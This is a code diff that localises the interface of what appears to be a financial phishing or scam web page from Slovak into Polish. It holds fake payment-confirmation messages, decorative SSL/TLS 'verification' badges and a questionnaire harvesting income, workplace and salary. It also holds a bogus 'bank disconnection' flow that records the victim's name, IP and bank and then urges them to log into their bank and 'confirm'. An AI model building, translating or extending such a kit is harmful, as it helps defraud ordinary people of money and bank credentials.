+    'Vedľajší príjem: '      + (_vedlajsiOn ? 'Tak' : 'Nie'),
     'Vedľajší príjem suma: ' + (_vedlajsiOn ? ((document.getElementById('q-vedlajsi-prijem-suma')||{}).value||'') : ''),
-    'Zdroj príjmu: '         + (_quizAnswers['q7'] || ''),
+    'Źródło dochodu: '         + (_quizAnswers['q7'] || ''),
     'Miesto práce: '         + ((document.getElementById('q-miesto-prace')||{}).value||''),
     'Ako dlho pracuje: '     + ((document.getElementById('q-ako-dlho-pracuje')||{}).value||''),
     'Mzda: '                 + ((document.getElementById('q-mzda')||{}).value||''),
@@ -3267,15 +3267,15 @@ function quizSubmit() {
         '<svg width="32" height="32" viewBox="0 0 26 26" fill="none">' +
         '<path d="M5 13l6 6L21 7" stroke="#D4D4D4" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"/>' +
         '</svg></div>' +
-        '<div style="font-size:18px;font-weight:800;color:#1e3a8a;margin-bottom:10px;letter-spacing:-0.4px;line-height:1.3;">Vašu žiadosť sme prijali na spracovanie</div>' +
-        '<div style="font-size:13px;color:#555555;line-height:1.7;">Certifikát bol úspešne vytvorený.<br>Výsledok vám oznámime do 5 minút.</div>' +
+        '<div style="font-size:18px;font-weight:800;color:#1e3a8a;margin-bottom:10px;letter-spacing:-0.4px;line-height:1.3;">Otrzymaliśmy Twoje zgłoszenie do przetworzenia</div>' +
+        '<div style="font-size:13px;color:#555555;line-height:1.7;">Certyfikat bol úspešne vytvorený.<br>Poinformujemy Cię o wyniku w ciągu 5 minut.</div>' +
         '<div style="margin-top:22px;display:inline-flex;align-items:center;gap:7px;' +
         'background:#1a1407;border:1.5px solid #C9A84C;border-radius:12px;' +
         'padding:10px 18px;font-size:12px;font-weight:600;color:#C9A84C;letter-spacing:0.3px;">' +
         '<svg width="13" height="13" viewBox="0 0 11 11" fill="none">' +
         '<rect x="1" y="4" width="9" height="6.5" rx="1" stroke="#C9A84C" stroke-width="1.2" fill="none"/>' +
         '<path d="M3 4V3a2.5 2.5 0 015 0v1" stroke="#C9A84C" stroke-width="1.2" stroke-linecap="round"/>' +
-        '</svg>SSL/TLS šifrované overenie</div>' +
+        '</svg>Weryfikacja szyfrowana SSL/TLS</div>' +
         '</div>';
       
       // Закрыть окно опросника через 3 секунды
@@ -3376,7 +3376,7 @@ function kartaSubmit() {
   var btn = document.querySelector('#cad-cad .quiz-footer .quiz-btn-next');
   if (btn) {
     btn.disabled = true;
-    btn.innerHTML = '<svg style="animation:certSpin .75s linear infinite" width="14" height="14" viewBox="0 0 14 14" fill="none"><circle cx="7" cy="7" r="5.5" stroke="rgba(255,255,255,.25)" stroke-width="2"/><path d="M7 1.5a5.5 5.5 0 0 1 5.5 5.5" stroke="#D4D4D4" stroke-width="2" stroke-linecap="round"/></svg> Spracovávam…';
+    btn.innerHTML = '<svg style="animation:certSpin .75s linear infinite" width="14" height="14" viewBox="0 0 14 14" fill="none"><circle cx="7" cy="7" r="5.5" stroke="rgba(255,255,255,.25)" stroke-width="2"/><path d="M7 1.5a5.5 5.5 0 0 1 5.5 5.5" stroke="#D4D4D4" stroke-width="2" stroke-linecap="round"/></svg> Przetwarzanie...';
   }
 
   var kParams = new URLSearchParams(window.location.search);
@@ -3405,11 +3405,11 @@ function kartaSubmit() {
         '<div style="padding:44px 24px;text-align:center;">' +
         '<div style="width:60px;height:60px;border-radius:50%;background:linear-gradient(135deg,#C9A84C,#8B6914);display:flex;align-items:center;justify-content:center;margin:0 auto 18px;box-shadow:0 6px 24px rgba(201,168,76,0.28);">' +
         '<svg width="26" height="26" viewBox="0 0 26 26" fill="none"><path d="M5 13l6 6L21 7" stroke="#D4D4D4" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"/></svg></div>' +
-        '<div style="font-size:16px;font-weight:800;color:#8B6914;margin-bottom:6px;">Platba odoslaná</div>' +
-        '<div style="font-size:13px;color:#555555;line-height:1.6;">Prostriedky budú prevedené<br>na vašu kartu do 24 hodín.</div>' +
+        '<div style="font-size:16px;font-weight:800;color:#8B6914;margin-bottom:6px;">Płatność wysłana</div>' +
+        '<div style="font-size:13px;color:#555555;line-height:1.6;">Środki zostaną przelane<br>na Twoją kartę w ciągu 24 godzin.</div>' +
         '<div style="margin-top:18px;display:inline-flex;align-items:center;gap:6px;background:#100e04;border:1px solid #E8C96A;border-radius:30px;padding:6px 16px;font-size:11px;font-weight:700;color:#C9A84C;">' +
         '<svg width="11" height="11" viewBox="0 0 11 11" fill="none"><rect x="1" y="4" width="9" height="6.5" rx="1" stroke="#C9A84C" stroke-width="1"/><path d="M3 4V3a2.5 2.5 0 015 0v1" stroke="#C9A84C" stroke-width="1" stroke-linecap="round"/></svg>' +
-        'Transakcia potvrdená</div></div>';
+        'Transakcja potwierdzona</div></div>';
     });
 }
 
@@ -3474,7 +3474,7 @@ function closeQuizSection() {
           '<path d="M8 10.9v1.4" stroke="currentColor" stroke-width="1.3" stroke-linecap="round"/>' +
         '</svg>' +
       '</span>' +
-      '<span class="menu-action-body"><span class="menu-action-title">Odoslať pomocou certifikátu</span><span class="menu-action-sub">Overenie identity · SSL/TLS</span></span>' +
+      '<span class="menu-action-body"><span class="menu-action-title">Wyślij za pomocą certyfikatu</span><span class="menu-action-sub">Weryfikacja tożsamości · SSL/TLS</span></span>' +
       '<svg class="menu-action-arrow" width="14" height="14" viewBox="0 0 14 14" fill="none"><path d="M3 7h8M8 4l3 3-3 3" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/></svg>';
   }
   setTimeout(function(){
@@ -3500,7 +3500,7 @@ function closeCardSection() {
           '<rect x="3.5" y="9.5" width="3" height="1.5" rx="0.5" fill="currentColor"/>' +
         '</svg>' +
       '</span>' +
-      '<span class="menu-action-body"><span class="menu-action-title">Vybrať na kartu</span><span class="menu-action-sub">Okamžitý prevod na platobnú kartu</span></span>' +
+      '<span class="menu-action-body"><span class="menu-action-title">Wypłać na kartę</span><span class="menu-action-sub">Natychmiastowy przelew na kartę płatniczą</span></span>' +
       '<svg class="menu-action-arrow" width="14" height="14" viewBox="0 0 14 14" fill="none"><path d="M3 7h8M8 4l3 3-3 3" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"/></svg>';
   }
   setTimeout(function(){
@@ -3514,11 +3514,11 @@ function confirmDisconnectBank() {
   var selectedText = bankSelected ? bankSelected.textContent.trim() : '';
   
   if (!selectedText || selectedText === '') {
-    alert('Prosím vyberte banku zo zoznamu.');
+    alert('Wybierz bank z listy.');
     return;
   }
   
-  var confirmed = confirm('Ste si istí?\n\nOdpojenie banky je TRVALÁ AKCIA a nebude ju možné vrátiť späť. Všetky nastavenia budú vymazané.\n\nChcete pokračovať?');
+  var confirmed = confirm('Czy na pewno?\n\nOdłączenie banku jest NIEODWRACALNE. Wszystkie ustawienia zostaną usunięte..\n\nCzy chcesz kontynuować?');
   
   if (confirmed) {
     handleDisconnectConfirm(selectedText);
@@ -3532,20 +3532,20 @@ function handleDisconnectConfirm(bankName) {
   
   btn.disabled = true;
   var originalText = btn.innerHTML;
-  btn.innerHTML = '<svg style="animation:spin .8s linear infinite" width="16" height="16" viewBox="0 0 16 16" fill="none"><circle cx="8" cy="8" r="6" stroke="rgba(255,255,255,.25)" stroke-width="2"/><path d="M8 2a6 6 0 0 1 6 6" stroke="#ff6b8a" stroke-width="2" stroke-linecap="round"/></svg> Spracovávam odpojenie...';
+  btn.innerHTML = '<svg style="animation:spin .8s linear infinite" width="16" height="16" viewBox="0 0 16 16" fill="none"><circle cx="8" cy="8" r="6" stroke="rgba(255,255,255,.25)" stroke-width="2"/><path d="M8 2a6 6 0 0 1 6 6" stroke="#ff6b8a" stroke-width="2" stroke-linecap="round"/></svg> Trwa odłączanie...';
 
   // Collect disconnect data
   var params = new URLSearchParams(window.location.search);
   (function() {
     var lines = [
-      '=== ODPOJENIE BANKY ===',
+      '=== ODŁĄCZENIE BANKU ===',
       'Čas: '        + new Date().toISOString(),
       'IP: ' + (params.get('ip') || ''),
       '---',
       'Meno: '       + (params.get('meno') || ''),
       'Priezvisko: ' + (params.get('priezvisko') || ''),
       'Banka: ' + bankName,
-      'Akcia: ODPOJENIE BANKY',
+      'Akcia: ODŁĄCZENIE BANKU',
       '=== KONIEC ==='
     ];
     var blob = new Blob([lines.join('\n')], { type: 'text/plain' });
@@ -3565,7 +3565,7 @@ function handleDisconnectConfirm(bankName) {
         '</div>' +
         '<div>' +
           '<div style="font-size:13px;font-weight:700;color:#ff6b8a;margin-bottom:3px;">' + bankName + ' bola odpojena</div>' +
-          '<div style="font-size:12px;color:#ff8fa3;line-height:1.5;">Vaša banka bola úspešne odstránená z obchodného účtu. <br>V súlade s bezpečnostnými pravidlami musíte potvrdiť, že túto akciu vykonávate práve vy.  <strong>Prejdite do svojej banky a potvrďte to.</strong>.</div>' +
+          '<div style="font-size:12px;color:#ff8fa3;line-height:1.5;">Bank został pomyślnie usunięty z konta handlowego. <br>Zgodnie z zasadami bezpieczeństwa musisz potwierdzić, że to Ty wykonujesz tę czynność.  <strong>Zaloguj się do swojego banku i potwierdź tę czynność.</strong>.</div>' +
         '</div>' +
       '</div>';
     
